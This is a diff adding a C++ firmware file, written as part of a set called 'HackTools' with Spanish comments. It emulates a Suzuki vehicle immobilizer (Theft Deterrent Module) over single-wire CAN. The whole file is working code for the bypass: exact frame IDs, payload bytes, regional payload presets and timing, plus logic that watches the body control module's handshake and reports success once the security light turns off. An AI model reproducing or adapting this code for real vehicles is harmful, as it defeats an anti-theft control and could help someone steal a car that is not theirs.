@@ -1,0 +1,733 @@
+/*
+ * SuzukiTDM.cpp — Simulador TDM Suzuki v3.0
+ * ThuleTech HackTools v5.3
+ *
+ * FSM ESTRICTA de 3 fases — Non-blocking:
+ *   Fase A: COUNTDOWN (5→0) — NO TX, usuario sincroniza llave
+ *   Fase B: TRIGGER — Sub-FSM non-blocking:
+ *     B.0 HV_WAKEUP  — Pulso 12V via TJA1054T
+ *     B.1 BURST_621  — Exactamente 3× 0x621 (DLC:4) con 20ms gaps
+ *     B.2 FIRST_641  — Primer 0x641 → transición a Fase C
+ *     ⚠ trigger_complete_ = true → 0x621 BLOQUEADO para siempre
+ *   Fase C: LOOP — SOLO 0x641 con intervalo 100-200ms
+ *
+ * NVS ZENKAI: Persiste resultados BCM para recovery post-crash.
+ *
+ * Usa millis() — NUNCA delay().
+ */
+#include "SuzukiTDM.h"
+#include "drivers/SWCAN_Driver.h"
+#include "core/NVSManager.h"
+#include "core/NVSShadow.h"
+
+// ═══════════════════════════════════════════════════════════════════════════
+//  CONSTRUCTOR
+// ═══════════════════════════════════════════════════════════════════════════
+SuzukiTDM::SuzukiTDM(SWCANDriver* swcan)
+    : swcan_(swcan)
+{
+    memset(&stats_, 0, sizeof(stats_));
+    memset(&zenkai_, 0, sizeof(zenkai_));
+    memset(events_, 0, sizeof(events_));
+    loadZenkaiFromNVS();
+}
+
+// ═══════════════════════════════════════════════════════════════════════════
+//  START
+// ═══════════════════════════════════════════════════════════════════════════
+void SuzukiTDM::start()
+{
+    if (running_) {
+        Serial.println("[SUZUKI TDM] Ya en ejecución — ignorando");
+        return;
+    }
+    if (!swcan_ || !swcan_->isInitialized()) {
+        Serial.println("[SUZUKI TDM] ERROR: SWCAN no inicializado");
+        return;
+    }
+
+    Serial.println("╔══════════════════════════════════════════════════╗");
+    Serial.println("║  SUZUKI TDM v3.0 — FSM ESTRICTA 3-FASES        ║");
+    Serial.printf( "║  Modo: %-10s  Intervalo: %lums              \n", getModeName(), interval_ms_);
+    Serial.printf( "║  Wake-up 0x621: EXACTAMENTE %d× (Fase B only)   \n", wakeup_count_);
+    Serial.println("║  Fase C: SOLO 0x641 — 0x621 BLOQUEADO           ║");
+    Serial.printf( "║  SWCAN: %s                                      \n", swcan_->getSpeedName());
+    Serial.println("╚══════════════════════════════════════════════════╝");
+
+    running_ = true;
+    trigger_complete_ = false;  // Reset lockout para nuevo procedimiento
+    memset(&stats_, 0, sizeof(stats_));
+    eventCount_ = 0;
+    burst_count_ = 0;
+    burst_in_pause_ = false;
+
+    // Reset sub-FSM de Fase B
+    trigSub_ = TRIG_HV_WAKEUP;
+    trigBurstIdx_ = 0;
+    trigLastMs_ = 0;
+    trigHvDone_ = false;
+
+    proc_start_ms_ = millis();
+    last_status_ms_ = millis();
+
+    // Incrementar intentos Zenkai
+    zenkai_.total_attempts++;
+
+    pushEvent("Procedimiento v3.0 iniciado");
+    transitionTo(STDM_COUNTDOWN);
+}
+
+// ═══════════════════════════════════════════════════════════════════════════
+//  STOP
+// ═══════════════════════════════════════════════════════════════════════════
+void SuzukiTDM::stop()
+{
+    if (!running_) return;
+
+    // Acumular tiempo si estábamos en loop
+    if (phase_ == STDM_LOOP && loop_start_ms_ > 0) {
+        stats_.total_on_time_ms += (millis() - loop_start_ms_);
+    }
+
+    uint32_t total_s = getElapsedSeconds();
+    Serial.println("╔══════════════════════════════════════════════════╗");
+    Serial.println("║  SUZUKI TDM v3.0 — DETENIDO                     ║");
+    Serial.printf( "║  Tiempo: %lus  Modo: %s                         \n", total_s, getModeName());
+    Serial.printf( "║  0x641 TX: %lu OK  0x621 TX: %lu (trigger)      \n", stats_.frames_641_sent, stats_.frames_621_sent);
+    Serial.printf( "║  Fallos: %lu  BCM 0x241: %lu                    \n", stats_.frames_failed, stats_.bcm_challenges);
+    Serial.printf( "║  BCM: %s  Handshake: %s  SecLight: %s           \n",
+        stats_.bcm_responding ? "OK" : "No",
+        stats_.handshake_ok ? "OK" : "No",
+        stats_.security_light_off ? "OFF" : "ON");
+    Serial.printf( "║  0x621 lockout: %s                               \n",
+        trigger_complete_ ? "ACTIVO (nunca más)" : "pendiente");
+    Serial.println("╚══════════════════════════════════════════════════╝");
+
+    // Actualizar Zenkai con resultados finales
+    zenkai_.last_attempt_ms = millis() - proc_start_ms_;
+    zenkai_.bcm_responded = stats_.bcm_responding;
+    zenkai_.handshake_achieved = stats_.handshake_ok;
+    zenkai_.security_off = stats_.security_light_off;
+    zenkai_.total_641_sent += stats_.frames_641_sent;
+    zenkai_.total_621_sent += stats_.frames_621_sent;
+    saveZenkaiToNVS();
+
+    pushEvent("Detenido — Zenkai guardado");
+    running_ = false;
+    phase_ = STDM_IDLE;
+}
+
+// ═══════════════════════════════════════════════════════════════════════════
+//  UPDATE — FSM principal, llamar desde loop(), NUNCA bloquea
+// ═══════════════════════════════════════════════════════════════════════════
+void SuzukiTDM::update()
+{
+    if (!running_) return;
+    uint32_t now = millis();
+
+    // Siempre monitorear SWCAN (en cualquier fase)
+    readSWCAN();
+
+    switch (phase_) {
+
+    // ─── FASE A: COUNTDOWN — Solo espera, NO TX ─────────────────────
+    case STDM_COUNTDOWN: {
+        uint32_t elapsed = now - phase_start_ms_;
+        uint32_t total_ms = (uint32_t)countdown_total_ * 1000;
+
+        if (now - last_status_ms_ >= 1000) {
+            last_status_ms_ = now;
+            uint8_t remaining = getCountdown();
+            if (remaining > 0)
+                Serial.printf("[SUZUKI TDM] COUNTDOWN: %d...\n", remaining);
+        }
+        if (elapsed >= total_ms) {
+            Serial.println("[SUZUKI TDM] ¡AHORA! — Gire llave a ON/RUN");
+            pushEvent("Countdown OK → TRIGGER");
+            transitionTo(STDM_TRIGGER);
+        }
+        break;
+    }
+
+    // ─── FASE B: TRIGGER — Sub-FSM non-blocking ────────────────────
+    case STDM_TRIGGER: {
+        phaseB_update(now);
+        break;
+    }
+
+    // ─── FASE C: LOOP — SOLO 0x641 (0x621 BLOQUEADO) ──────────────
+    case STDM_LOOP: {
+        switch (mode_) {
+            case SMODE_STANDARD: loopStandard(now); break;
+            case SMODE_ROLLING:  loopRolling(now);  break;
+            case SMODE_REACTIVE: loopReactive(now);  break;
+            case SMODE_BURST:    loopBurst(now);     break;
+        }
+        printProgress();
+
+        // Guardar Zenkai periódicamente (cada 30s) si BCM responde
+        if (stats_.bcm_responding && (now - last_status_ms_ < 100)) {
+            zenkai_.bcm_responded = true;
+            zenkai_.total_641_sent += stats_.frames_641_sent;
+            // No guardar en cada loop — solo al final o periódicamente
+        }
+        break;
+    }
+
+    case STDM_IDLE:
+    default:
+        break;
+    }
+}
+
+// ═══════════════════════════════════════════════════════════════════════════
+//  FASE B: Sub-FSM Non-blocking
+//  B.0 → HV Wake-Up (delegado a SWCAN, blocking pero único)
+//  B.1 → Exactamente 3× 0x621 con 20ms entre cada uno (millis-based)
+//  B.2 → Primer 0x641 → transición a Fase C
+// ═══════════════════════════════════════════════════════════════════════════
+void SuzukiTDM::phaseB_update(uint32_t now)
+{
+    switch (trigSub_) {
+
+    // ── B.0: HV Wake-Up ──
+    case TRIG_HV_WAKEUP: {
+        if (!trigHvDone_ && swcan_) {
+            if (skipHv_) {
+                Serial.println("[SUZUKI TDM] Fase B.0: HV Wake-Up SKIP (llave ON — ECUs ya despiertas)");
+                pushEvent("HV Skip (llave ON)");
+            } else {
+                Serial.println("[SUZUKI TDM] Fase B.0: HV Wake-Up...");
+                // HV wake-up is blocking (~150ms) — acceptable for one-time trigger
+                swcan_->hvWakeUp();
+                pushEvent("HV Wake-Up completado");
+            }
+            trigHvDone_ = true;
+        }
+        // Transicionar a burst 0x621
+        trigSub_ = TRIG_BURST_621;
+        trigBurstIdx_ = 0;
+        trigLastMs_ = now;
+        Serial.printf("[SUZUKI TDM] Fase B.1: Enviando %d× 0x621...\n", wakeup_count_);
+        break;
+    }
+
+    // ── B.1: Exactamente N× 0x621 (non-blocking 20ms gaps) ──
+    case TRIG_BURST_621: {
+        if (trigBurstIdx_ < wakeup_count_) {
+            // Esperar 20ms entre cada 0x621
+            if (now - trigLastMs_ >= 20) {
+                if (send621Frame()) {
+                    trigBurstIdx_++;
+                    Serial.printf("[SUZUKI TDM]   0x621 #%d/%d OK\n",
+                        trigBurstIdx_, wakeup_count_);
+                } else {
+                    Serial.printf("[SUZUKI TDM]   0x621 #%d FALLO\n",
+                        trigBurstIdx_ + 1);
+                    trigBurstIdx_++;  // Contar igual para no quedarse en loop
+                }
+                trigLastMs_ = now;
+            }
+        } else {
+            // ═══ LOCKOUT: 0x621 completado → NUNCA MÁS ═══
+            trigger_complete_ = true;
+            Serial.printf("[SUZUKI TDM] ★ 0x621 COMPLETADO (%d enviados) — BLOQUEADO PERMANENTE\n",
+                stats_.frames_621_sent);
+            pushEvent("0x621 LOCKOUT activado");
+
+            trigSub_ = TRIG_FIRST_641;
+            trigLastMs_ = now;
+        }
+        break;
+    }
+
+    // ── B.2: Primer 0x641 ──
+    case TRIG_FIRST_641: {
+        if (sendTDMFrame()) {
+            Serial.println("[SUZUKI TDM] Fase B.2: Primer 0x641 OK → Fase C");
+            pushEvent("Primer 0x641 OK → LOOP");
+        } else {
+            Serial.println("[SUZUKI TDM] FALLO primer 0x641 — continuando a Fase C");
+            pushEvent("ERROR: Fallo primer 0x641");
+        }
+        trigSub_ = TRIG_DONE;
+        transitionTo(STDM_LOOP);
+        break;
+    }
+
+    case TRIG_DONE:
+    default:
+        // Safety: si llegamos aquí, ir a LOOP
+        transitionTo(STDM_LOOP);
+        break;
+    }
+}
+
+// ═══════════════════════════════════════════════════════════════════════════
+//  SEND 0x621 — GUARDED: Solo en Fase B, bloqueado después
+// ═══════════════════════════════════════════════════════════════════════════
+bool SuzukiTDM::send621Frame()
+{
+    // ═══ GUARD: 0x621 PROHIBIDO si trigger ya completó ═══
+    if (trigger_complete_) {
+        Serial.println("[SUZUKI TDM] ⛔ send621 BLOCKED — trigger_complete_ = true");
+        return false;
+    }
+    if (phase_ != STDM_TRIGGER) {
+        Serial.println("[SUZUKI TDM] ⛔ send621 BLOCKED — solo permitido en Fase B");
+        return false;
+    }
+    if (!swcan_) return false;
+
+    // 0x621: DLC=4, payload = 01 BD DF DB
+    uint8_t wakeData[4] = {0x01, 0xBD, 0xDF, 0xDB};
+    bool ok = swcan_->sendMessage(ID_TDM_PRESENCE, wakeData, 4);
+    if (ok) {
+        stats_.frames_621_sent++;
+    } else {
+        stats_.frames_failed++;
+    }
+    return ok;
+}
+
+// ═══════════════════════════════════════════════════════════════════════════
+//  LOOP MODES — Fase C: SOLO 0x641
+// ═══════════════════════════════════════════════════════════════════════════
+
+// ── STANDARD: envío periódico cada interval_ms_ ──
+void SuzukiTDM::loopStandard(uint32_t now)
+{
+    if (now - last_tx_ms_ >= interval_ms_) {
+        sendTDMFrame();
+        last_tx_ms_ = now;
+    }
+}
+
+// ── ROLLING: igual que standard pero byte N incrementa ──
+void SuzukiTDM::loopRolling(uint32_t now)
+{
+    if (now - last_tx_ms_ >= interval_ms_) {
+        stats_.rolling_counter = (stats_.rolling_counter + 1) & 0x0F;
+        payload_[rolling_byte_idx_] = stats_.rolling_counter;
+        sendTDMFrame();
+        last_tx_ms_ = now;
+    }
+}
+
+// ── REACTIVE: solo envía 0x641 cuando llega 0x241 del BCM ──
+void SuzukiTDM::loopReactive(uint32_t now)
+{
+    if (stats_.bcm_pulse_pending) {
+        stats_.bcm_pulse_pending = false;
+        sendTDMFrame();
+        last_tx_ms_ = now;
+        if (stats_.frames_641_sent <= 5) {
+            Serial.printf("[SUZUKI TDM] REACTIVE: 0x641 enviado (respuesta a BCM #%lu)\n",
+                stats_.bcm_challenges);
+        }
+    }
+    // Timeout: si BCM no responde en 5s, enviar uno de cortesía
+    if (now - last_tx_ms_ >= 5000) {
+        sendTDMFrame();
+        last_tx_ms_ = now;
+        Serial.println("[SUZUKI TDM] REACTIVE: Timeout 5s — enviando 0x641 de cortesía");
+    }
+}
+
+// ── BURST: 5 frames seguidos + 1 segundo de silencio ──
+void SuzukiTDM::loopBurst(uint32_t now)
+{
+    if (burst_in_pause_) {
+        if (now - burst_pause_start_ >= 1000) {
+            burst_in_pause_ = false;
+            burst_count_ = 0;
+        }
+    } else {
+        if (burst_count_ < 5) {
+            if (now - last_tx_ms_ >= 30) {
+                sendTDMFrame();
+                last_tx_ms_ = now;
+                burst_count_++;
+            }
+        } else {
+            burst_in_pause_ = true;
+            burst_pause_start_ = now;
+        }
+    }
+}
+
+// ═══════════════════════════════════════════════════════════════════════════
+//  TRANSITION
+// ═══════════════════════════════════════════════════════════════════════════
+void SuzukiTDM::transitionTo(SuzukiTDMPhase newPhase)
+{
+    phase_ = newPhase;
+    phase_start_ms_ = millis();
+
+    switch (newPhase) {
+        case STDM_COUNTDOWN:
+            Serial.printf("[SUZUKI TDM] ═══ FASE A: COUNTDOWN (%ds) — NO TX ═══\n", countdown_total_);
+            break;
+        case STDM_TRIGGER:
+            trigSub_ = TRIG_HV_WAKEUP;
+            trigBurstIdx_ = 0;
+            trigHvDone_ = false;
+            trigLastMs_ = millis();
+            Serial.printf("[SUZUKI TDM] ═══ FASE B: TRIGGER — %d× 0x621 + primer 0x641 ═══\n", wakeup_count_);
+            break;
+        case STDM_LOOP:
+            loop_start_ms_ = millis();
+            last_tx_ms_ = millis();
+            burst_count_ = 0;
+            burst_in_pause_ = false;
+            // Purgar cola TX del Phase B para evitar saturación al entrar
+            if (swcan_) swcan_->purgeTransmitQueue();
+            Serial.printf("[SUZUKI TDM] ═══ FASE C: LOOP [%s] SOLO 0x641 cada %lums ═══\n",
+                getModeName(), interval_ms_);
+            Serial.println("[SUZUKI TDM] ⛔ 0x621 BLOQUEADO PERMANENTE — trigger_complete_ = true");
+            break;
+        default: break;
+    }
+}
+
+// ═══════════════════════════════════════════════════════════════════════════
+//  SEND TDM FRAME — 0x641 ONLY (Fase C keep-alive)
+//  ⚠ NUNCA envía 0x621 desde aquí
+// ═══════════════════════════════════════════════════════════════════════════
+bool SuzukiTDM::sendTDMFrame()
+{
+    if (!swcan_) return false;
+
+    uint8_t d[8] = {0};
+    memcpy(d, payload_, payload_len_);
+
+    bool ok = swcan_->sendMessage(ID_TDM_RESPONSE, d, payload_len_);
+    if (ok) {
+        stats_.frames_641_sent++;
+    } else {
+        stats_.frames_failed++;
+    }
+    return ok;
+}
+
+// ═══════════════════════════════════════════════════════════════════════════
+//  READ SWCAN — Monitorear bus (todas las fases)
+// ═══════════════════════════════════════════════════════════════════════════
+// ═══════════════════════════════════════════════════════════════════════════
+//  FEED DE FRAMES DESDE BUSQUEUE (reemplaza lectura directa TWAI)
+// ═══════════════════════════════════════════════════════════════════════════
+void SuzukiTDM::feedFrame(uint32_t id, const uint8_t* data, uint8_t len)
+{
+    if (!running_) return;
+
+    last_rx_ms_ = millis();
+
+    // ── BCM Challenge 0x241 ──
+    if (id == ID_BCM_CHALLENGE) {
+        stats_.bcm_challenges++;
+        stats_.bcm_responding = true;
+        stats_.bcm_pulse_pending = true;
+
+        // Guardar últimos datos BCM en Zenkai
+        zenkai_.bcm_responded = true;
+        zenkai_.last_bcm_len = (len > 8) ? 8 : len;
+        memcpy(zenkai_.last_bcm_data, data, zenkai_.last_bcm_len);
+
+        if (phase_ == STDM_LOOP && stats_.bcm_challenges <= 5) {
+            Serial.printf("[SUZUKI TDM] BCM 0x241 #%lu: [", stats_.bcm_challenges);
+            for (uint8_t i = 0; i < len && i < 8; i++) {
+                if (i > 0) Serial.print(" ");
+                if (data[i] < 0x10) Serial.print("0");
+                Serial.print(data[i], HEX);
+            }
+            Serial.println("]");
+        }
+    }
+
+    // ── Handshake 0xF8 ──
+    if (id == ID_IMMOBILIZER && len >= 4) {
+        if (data[3] == 0x00 && !stats_.handshake_ok) {
+            stats_.handshake_ok = true;
+            zenkai_.handshake_achieved = true;
+            pushEvent("Handshake 0xF8 OK");
+            Serial.println("[SUZUKI TDM] ★ HANDSHAKE OK — BCM acepta TDM");
+            saveZenkaiToNVS();  // Persistir inmediatamente
+        }
+    }
+
+    // ── Security Light 0x1F9 ──
+    if (id == ID_SECURITY_STATUS && len >= 1) {
+        if (!stats_.security_light_off && (data[0] & 0x04) == 0) {
+            stats_.security_light_off = true;
+            zenkai_.security_off = true;
+            pushEvent("Security Light OFF");
+            Serial.println("[SUZUKI TDM] ★ SECURITY LIGHT OFF — ¡Exitoso!");
+            saveZenkaiToNVS();  // Persistir inmediatamente
+        }
+    }
+}
+
+// ── Legacy readSWCAN() — ya no lee directo del TWAI ──
+// Los frames ahora llegan via feedFrame() desde BusQueue pipeline
+void SuzukiTDM::readSWCAN()
+{
+    // NOOP — frames llegan via feedFrame() desde onMonitorFrame()
+    // Se mantiene el método para no romper la interfaz
+}
+
+// ═══════════════════════════════════════════════════════════════════════════
+//  CONFIGURACIÓN DE MODO Y TIMING
+// ═══════════════════════════════════════════════════════════════════════════
+void SuzukiTDM::setMode(SuzukiTDMMode m)
+{
+    mode_ = m;
+    Serial.printf("[SUZUKI TDM] Modo: %s\n", getModeName());
+    pushEvent(getModeName());
+}
+
+void SuzukiTDM::setSpeed(SuzukiTDMSpeed spd)
+{
+    switch (spd) {
+        case SSPEED_FAST:     interval_ms_ = 100; break;
+        case SSPEED_STANDARD: interval_ms_ = 200; break;
+        case SSPEED_SLOW:     interval_ms_ = 500; break;
+    }
+    Serial.printf("[SUZUKI TDM] Intervalo: %lums\n", interval_ms_);
+}
+
+void SuzukiTDM::setInterval(uint32_t ms)
+{
+    interval_ms_ = (ms < 10) ? 10 : (ms > 5000 ? 5000 : ms);
+    Serial.printf("[SUZUKI TDM] Intervalo custom: %lums\n", interval_ms_);
+}
+
+void SuzukiTDM::requestResync()
+{
+    if (!running_) return;
+    Serial.println("[SUZUKI TDM] Re-sync: Reiniciando desde Fase A...");
+
+    // Acumular tiempo
+    if (phase_ == STDM_LOOP && loop_start_ms_ > 0) {
+        stats_.total_on_time_ms += (millis() - loop_start_ms_);
+    }
+    stats_.cycles_completed++;
+
+    // Reset trigger para nuevo ciclo
+    trigger_complete_ = false;
+    trigSub_ = TRIG_HV_WAKEUP;
+    trigBurstIdx_ = 0;
+    trigHvDone_ = false;
+
+    pushEvent("Re-sync → Fase A");
+    transitionTo(STDM_COUNTDOWN);
+}
+
+// ═══════════════════════════════════════════════════════════════════════════
+//  PAYLOAD
+// ═══════════════════════════════════════════════════════════════════════════
+void SuzukiTDM::setPayload(const uint8_t* data, uint8_t len)
+{
+    payload_len_ = (len > 8) ? 8 : len;
+    memcpy(payload_, data, payload_len_);
+    Serial.print("[SUZUKI TDM] Payload: [");
+    for (uint8_t i = 0; i < payload_len_; i++) {
+        if (i > 0) Serial.print(" ");
+        if (payload_[i] < 0x10) Serial.print("0");
+        Serial.print(payload_[i], HEX);
+    }
+    Serial.println("]");
+}
+
+void SuzukiTDM::setPayloadByte(uint8_t index, uint8_t value)
+{
+    if (index < 8) {
+        payload_[index] = value;
+        Serial.printf("[SUZUKI TDM] Payload[%d] = 0x%02X\n", index, value);
+    }
+}
+
+void SuzukiTDM::setPayloadUSA()
+{
+    uint8_t p[8] = {0x01, 0xBD, 0xDF, 0xDB, 0x40, 0x00, 0x00, 0x00};
+    setPayload(p, 8);
+    pushEvent("Payload: USA (0x40)");
+}
+
+void SuzukiTDM::setPayloadCanadian()
+{
+    uint8_t p[8] = {0x01, 0xBD, 0xDF, 0xDB, 0x60, 0x00, 0x00, 0x00};
+    setPayload(p, 8);
+    pushEvent("Payload: Canadian (0x60)");
+}
+
+// ═══════════════════════════════════════════════════════════════════════════
+//  GETTERS
+// ═══════════════════════════════════════════════════════════════════════════
+const char* SuzukiTDM::getPhaseName() const
+{
+    switch (phase_) {
+        case STDM_COUNTDOWN: return "COUNTDOWN";
+        case STDM_TRIGGER:   return "TRIGGER";
+        case STDM_LOOP:      return "LOOP";
+        default:             return "IDLE";
+    }
+}
+
+const char* SuzukiTDM::getModeName() const
+{
+    switch (mode_) {
+        case SMODE_STANDARD: return "STANDARD";
+        case SMODE_ROLLING:  return "ROLLING";
+        case SMODE_REACTIVE: return "REACTIVE";
+        case SMODE_BURST:    return "BURST";
+        default:             return "STANDARD";
+    }
+}
+
+uint8_t SuzukiTDM::getCountdown() const
+{
+    if (phase_ != STDM_COUNTDOWN) return 0;
+    uint32_t elapsed_ms = millis() - phase_start_ms_;
+    uint32_t total_ms = (uint32_t)countdown_total_ * 1000;
+    if (elapsed_ms >= total_ms) return 0;
+    return (uint8_t)((total_ms - elapsed_ms + 999) / 1000);
+}
+
+uint32_t SuzukiTDM::getElapsedSeconds() const
+{
+    if (!running_) return 0;
+    return (millis() - proc_start_ms_) / 1000;
+}
+
+uint32_t SuzukiTDM::getLoopElapsedMs() const
+{
+    if (phase_ != STDM_LOOP) return 0;
+    return millis() - loop_start_ms_;
+}
+
+// ═══════════════════════════════════════════════════════════════════════════
+//  NVS ZENKAI — Persistencia de resultados BCM
+// ═══════════════════════════════════════════════════════════════════════════
+void SuzukiTDM::saveZenkaiToNVS()
+{
+    // Shadow save: dual-copy con CRC32 para protección anti-corrupción
+    NVSShadow::saveBlob("zenkai", &zenkai_, sizeof(SuzukiZenkai));
+
+    Serial.printf("[SUZUKI TDM] Zenkai guardado (Shadow) — BCM:%s H:%s S:%s attempts:%lu\n",
+        zenkai_.bcm_responded ? "OK" : "No",
+        zenkai_.handshake_achieved ? "OK" : "No",
+        zenkai_.security_off ? "OFF" : "ON",
+        zenkai_.total_attempts);
+}
+
+void SuzukiTDM::loadZenkaiFromNVS()
+{
+    // Shadow load: verifica CRC de ambas copias, fallback automático
+    SuzukiZenkai loaded;
+    if (NVSShadow::loadBlob("zenkai", &loaded, sizeof(SuzukiZenkai))) {
+        zenkai_ = loaded;
+        if (zenkai_.total_attempts > 0) {
+            Serial.printf("[SUZUKI TDM] Zenkai cargado (Shadow) — %lu intentos, BCM:%s, H:%s\n",
+                zenkai_.total_attempts,
+                zenkai_.bcm_responded ? "OK" : "No",
+                zenkai_.handshake_achieved ? "OK" : "No");
+        }
+    } else {
+        // Fallback: intentar formato legacy (NVSManager directo)
+        uint32_t legacyAttempts = NVSManager::loadStateU32("zk_attempts", 0);
+        if (legacyAttempts > 0) {
+            Serial.println("[SUZUKI TDM] Migrando Zenkai legacy → Shadow...");
+            zenkai_.total_attempts = legacyAttempts;
+            zenkai_.total_641_sent = NVSManager::loadStateU32("zk_641_total", 0);
+            zenkai_.total_621_sent = NVSManager::loadStateU32("zk_621_total", 0);
+            zenkai_.last_attempt_ms = NVSManager::loadStateU32("zk_last_ms", 0);
+            zenkai_.bcm_responded = NVSManager::loadState("zk_bcm", "0") == "1";
+            zenkai_.handshake_achieved = NVSManager::loadState("zk_hshk", "0") == "1";
+            zenkai_.security_off = NVSManager::loadState("zk_secoff", "0") == "1";
+            zenkai_.last_bcm_len = NVSManager::getU8("zk_bcm_l", 0);
+            if (zenkai_.last_bcm_len > 0 && zenkai_.last_bcm_len <= 8) {
+                NVSManager::getBlob("zk_bcm_d", zenkai_.last_bcm_data, zenkai_.last_bcm_len);
+            }
+            saveZenkaiToNVS();  // Migrar a Shadow
+            Serial.println("[SUZUKI TDM] Migración Shadow completa");
+        } else {
+            Serial.println("[SUZUKI TDM] Zenkai — sin datos previos");
+        }
+    }
+}
+
+// ═══════════════════════════════════════════════════════════════════════════
+//  BUILD STATUS JSON
+// ═══════════════════════════════════════════════════════════════════════════
+String SuzukiTDM::buildStatusJSON() const
+{
+    String j; j.reserve(768);
+    j = "{\"type\":\"suzuki_tdm\"";
+    j += ",\"version\":\"3.0\"";
+    j += ",\"running\":"; j += running_ ? "true" : "false";
+    j += ",\"phase\":\""; j += getPhaseName(); j += "\"";
+    j += ",\"phase_id\":"; j += String(phase_);
+    j += ",\"mode\":\""; j += getModeName(); j += "\"";
+    j += ",\"mode_id\":"; j += String(mode_);
+    j += ",\"interval_ms\":"; j += String(interval_ms_);
+    j += ",\"countdown\":"; j += String(getCountdown());
+    j += ",\"elapsed_s\":"; j += String(getElapsedSeconds());
+    j += ",\"loop_ms\":"; j += String(getLoopElapsedMs());
+    j += ",\"wakeup_count\":"; j += String(wakeup_count_);
+    j += ",\"trigger_complete\":"; j += trigger_complete_ ? "true" : "false";
+    j += ",\"stats\":{";
+    j += "\"sent_641\":"; j += String(stats_.frames_641_sent);
+    j += ",\"sent_621\":"; j += String(stats_.frames_621_sent);
+    j += ",\"failed\":"; j += String(stats_.frames_failed);
+    j += ",\"bcm\":"; j += String(stats_.bcm_challenges);
+    j += ",\"cycles\":"; j += String(stats_.cycles_completed);
+    j += ",\"on_time_ms\":"; j += String(stats_.total_on_time_ms);
+    j += ",\"rolling\":"; j += String(stats_.rolling_counter);
+    j += ",\"bcm_ok\":"; j += stats_.bcm_responding ? "true" : "false";
+    j += ",\"security_off\":"; j += stats_.security_light_off ? "true" : "false";
+    j += ",\"handshake\":"; j += stats_.handshake_ok ? "true" : "false";
+    j += "}";
+    // Zenkai
+    j += ",\"zenkai\":{";
+    j += "\"attempts\":"; j += String(zenkai_.total_attempts);
+    j += ",\"bcm_ever\":"; j += zenkai_.bcm_responded ? "true" : "false";
+    j += ",\"handshake_ever\":"; j += zenkai_.handshake_achieved ? "true" : "false";
+    j += ",\"security_ever\":"; j += zenkai_.security_off ? "true" : "false";
+    j += ",\"total_641\":"; j += String(zenkai_.total_641_sent);
+    j += ",\"total_621\":"; j += String(zenkai_.total_621_sent);
+    j += "}";
+    j += "}";
+    return j;
+}
+
+// ═══════════════════════════════════════════════════════════════════════════
+//  PRINT PROGRESS
+// ═══════════════════════════════════════════════════════════════════════════
+void SuzukiTDM::printProgress()
+{
+    uint32_t now = millis();
+    if (now - last_status_ms_ < 10000) return;
+    last_status_ms_ = now;
+
+    uint32_t loop_s = getLoopElapsedMs() / 1000;
+    Serial.printf("[SUZUKI TDM] LOOP[%s] %lus | 641:%lu 621:%lu(locked) FAIL:%lu | BCM:%lu | H:%s S:%s\n",
+        getModeName(), loop_s,
+        stats_.frames_641_sent, stats_.frames_621_sent, stats_.frames_failed,
+        stats_.bcm_challenges,
+        stats_.handshake_ok ? "OK" : "--",
+        stats_.security_light_off ? "OFF" : "ON");
+}
+
+// ═══════════════════════════════════════════════════════════════════════════
+//  PUSH EVENT
+// ═══════════════════════════════════════════════════════════════════════════
+void SuzukiTDM::pushEvent(const char* detail)
+{
+    if (eventCount_ < MAX_EVENTS) {
+        events_[eventCount_].timestamp_ms = millis() - proc_start_ms_;
+        events_[eventCount_].phase = (uint8_t)phase_;
+        strncpy(events_[eventCount_].detail, detail, 47);
+        events_[eventCount_].detail[47] = '\0';
+        eventCount_++;
+    }
+}
